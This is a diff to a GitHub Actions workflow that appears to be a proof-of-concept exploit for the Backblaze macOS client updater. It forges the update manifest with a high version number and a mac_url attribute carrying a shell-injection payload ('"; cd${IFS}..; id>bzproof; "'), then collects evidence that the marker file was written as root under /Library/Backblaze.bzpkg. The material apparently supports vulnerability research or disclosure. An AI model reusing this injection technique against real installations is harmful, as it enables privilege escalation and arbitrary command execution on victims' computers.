@@ -71,7 +71,7 @@ jobs:
           s = live.decode("utf-8")
           assert "<autoupdate" in s
           s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
-          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#&quot;;id&gt;bzproof;&quot;.zip'
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#&quot;;cd${IFS}..;id&gt;bzproof;&quot;.zip'
           s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
           pathlib.Path("forged-clientversion.xml").write_text(s2)
           print("changed lines:")
@@ -111,6 +111,12 @@ jobs:
             cat "$WORK/work/bzproof" || true
             shasum -a 256 "$WORK/work/bzproof" || true
           fi
+          if [ -f /Library/Backblaze.bzpkg/bzproof ]; then
+            sudo stat -f 'uid=%u gid=%g size=%z mode=%Sp' /Library/Backblaze.bzpkg/bzproof | tee "$WORK/marker_stat.txt" || true
+            sudo cat /Library/Backblaze.bzpkg/bzproof | tee "$WORK/marker_content.txt" || true
+            sudo shasum -a 256 /Library/Backblaze.bzpkg/bzproof | tee "$WORK/marker_sha256.txt" || true
+            sudo cp /Library/Backblaze.bzpkg/bzproof "$WORK/bzproof_copy" || true
+          fi
           echo "----- bzupdates listing -----"
           sudo ls -la /Library/Backblaze.bzpkg/bzdata/bzupdates /Library/Backblaze.bzpkg/bzupdates 2>&1 | head -100
           echo "----- recent files -----"
@@ -131,3 +137,7 @@ jobs:
             ${{ runner.temp }}/issue5/zip.sha256
             ${{ runner.temp }}/issue5/forged.sha256
             ${{ runner.temp }}/issue5/bztransmit_logs.txt
+            ${{ runner.temp }}/issue5/marker_stat.txt
+            ${{ runner.temp }}/issue5/marker_content.txt
+            ${{ runner.temp }}/issue5/marker_sha256.txt
+            ${{ runner.temp }}/issue5/bzproof_copy
